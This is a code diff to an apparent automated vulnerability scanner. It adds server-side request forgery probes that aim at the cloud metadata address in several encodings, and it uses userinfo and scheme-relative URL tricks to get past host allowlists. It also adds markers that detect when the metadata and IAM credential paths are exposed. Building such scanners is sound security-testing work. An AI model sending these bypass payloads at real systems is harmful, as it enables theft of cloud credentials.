@@ -99,13 +99,64 @@ FILE_ORACLES = {
 # Cloud metadata content markers: if the target's SSRF fetch reached a
 # link-local metadata service, its listing/error text contains these.
 # None of them can appear by merely echoing our payload value.
+_SSRF_METADATA_MARKERS = ("ami-id", "instance-id", "iam/security-credentials",
+                          "AccessDenied", "Metadata-Flavor")
 SSRF_ORACLES = {
-    "ssrf_metadata": ("ami-id", "instance-id", "iam/security-credentials",
-                      "AccessDenied", "Metadata-Flavor"),
-    "ssrf_metadata_int": ("ami-id", "instance-id",
-                          "iam/security-credentials", "AccessDenied",
-                          "Metadata-Flavor"),
+    "ssrf_metadata": _SSRF_METADATA_MARKERS,
+    "ssrf_metadata_int": _SSRF_METADATA_MARKERS,
+    "ssrf_metadata_userinfo": _SSRF_METADATA_MARKERS,
+    "ssrf_metadata_userinfo_int": _SSRF_METADATA_MARKERS,
+    "ssrf_metadata_scheme_rel": _SSRF_METADATA_MARKERS,
 }
+_SSRF_METADATA_HOSTS = {"169.254.169.254", "2852039166", "0xa9fea9fe"}
+
+
+def _allowed_host(value) -> str | None:
+    text = str(value or "").strip()
+    if not text:
+        return None
+    if "://" not in text:
+        text = "http://" + text
+    try:
+        parsed = urlsplit(text)
+        host = (parsed.hostname or "").strip().lower().rstrip(".")
+        port = parsed.port
+    except ValueError:
+        return None
+    if not host or host in _SSRF_METADATA_HOSTS:
+        return None
+    if "." not in host and ":" not in host and host != "localhost":
+        return None
+    if ":" in host:
+        host = f"[{host}]"
+    return f"{host}:{port}" if port else host
+
+
+def _param_value(param, body, input_location, location) -> str:
+    if not param:
+        return ""
+    loc = (input_location or "query").lower()
+    if body:
+        if loc == "json":
+            try:
+                parsed = json.loads(body)
+            except (TypeError, ValueError):
+                parsed = None
+            if isinstance(parsed, dict) and param in parsed:
+                value = parsed[param]
+                return value if isinstance(value, str) else json.dumps(value)
+        else:
+            for key, value in parse_qsl(str(body), keep_blank_values=True):
+                if key == param:
+                    return value
+    try:
+        query = urlsplit(location or "").query
+    except ValueError:
+        return ""
+    for key, value in parse_qsl(query, keep_blank_values=True):
+        if key == param:
+            return value
+    return ""
 
 # SSTI oracles: probe_id -> (expected result, source expressions). The
 # result must appear while the source expression must not, proving the
@@ -451,7 +502,7 @@ class VulnResearchEngine:
         return first
 
     def _payloads(self, vuln_class: str, context: str, level: str,
-                  marker: str) -> list[dict]:
+                  marker: str, allowed_host: str | None = None) -> list[dict]:
         if vuln_class == "xss":
             # Reflection-context detection from a static baseline is unreliable
             # (a page can contain <script> while the reflection sink is an
@@ -681,6 +732,17 @@ class VulnResearchEngine:
                                      "/latest/meta-data/"})
                 out.append({"id": "ssrf_metadata_int",
                             "value": "http://2852039166/latest/meta-data/"})
+                allowed = _allowed_host(allowed_host)
+                if allowed:
+                    out.append({"id": "ssrf_metadata_userinfo",
+                                "value": f"http://{allowed}"
+                                         "@169.254.169.254/latest/meta-data/"})
+                    out.append({"id": "ssrf_metadata_userinfo_int",
+                                "value": f"http://{allowed}"
+                                         "@2852039166/latest/meta-data/"})
+                    out.append({"id": "ssrf_metadata_scheme_rel",
+                                "value": f"//{allowed}"
+                                         "@169.254.169.254/latest/meta-data/"})
             return out
         if vuln_class == "upload":
             out = [{"id": "upload_marker", "value": marker,
@@ -1126,8 +1188,9 @@ class VulnResearchEngine:
              method: str = "GET", body: str | None = None,
              context: str | None = None, baseline: dict | None = None,
              probes: dict | None = None, requester=None,
-             asset_id: int | None = None, marker: str | None = None,
-             input_location: str = "query") -> dict:
+              asset_id: int | None = None, marker: str | None = None,
+              input_location: str = "query",
+              allowed_host: str | None = None) -> dict:
         vuln_class = (vuln_class or "").lower()
         if vuln_class not in SUPPORTED_CLASSES:
             raise ValueError(f"unsupported vuln class: {vuln_class}")
@@ -1142,7 +1205,12 @@ class VulnResearchEngine:
         ctx = context or detect_context(_body(baseline or {}), location)
         if ctx not in CONTEXTS:
             ctx = "unknown"
-        payloads = self._payloads(vuln_class, ctx, level, marker)
+        allowed = None
+        if vuln_class == "ssrf":
+            allowed = _allowed_host(allowed_host) or _allowed_host(
+                _param_value(param, body, input_location, location))
+        payloads = self._payloads(vuln_class, ctx, level, marker,
+                                  allowed_host=allowed)
         negative = self._negative_control(vuln_class, marker)
         # Sanitized request shape persisted with any candidate so validation
         # can replay the original method/param/input-location/body instead
@@ -1443,11 +1511,18 @@ class VulnResearchEngine:
             try:
                 chosen = classes if classes is not None else \
                     self._classes_for_candidate(candidate)
+                extra = dict(kwargs)
+                extra.setdefault(
+                    "allowed_host",
+                    _allowed_host(candidate.value_sample)
+                    or _allowed_host(_param_value(
+                        candidate.name, candidate.body_template or None,
+                        candidate.location, endpoint)))
                 results.append(self.audit(
                     endpoint, param=candidate.name, classes=chosen,
                     method=candidate.method,
                     body=candidate.body_template or None,
-                    input_location=candidate.location, **kwargs))
+                    input_location=candidate.location, **extra))
             except ScopeError:
                 skipped += 1
                 continue
